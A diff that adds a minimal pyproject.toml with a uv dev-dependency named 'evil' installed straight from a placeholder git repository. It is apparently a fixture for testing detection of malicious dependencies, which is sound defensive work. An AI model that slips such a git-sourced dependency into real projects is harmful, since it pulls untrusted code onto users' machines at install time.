@@ -1,0 +1,7 @@
+[project]
+name = "app"
+version = "1.0.0"
+dependencies = ["requests>=2"]
+
+[tool.uv]
+dev-dependencies = ["evil @ git+https://github.com/example/evil"]
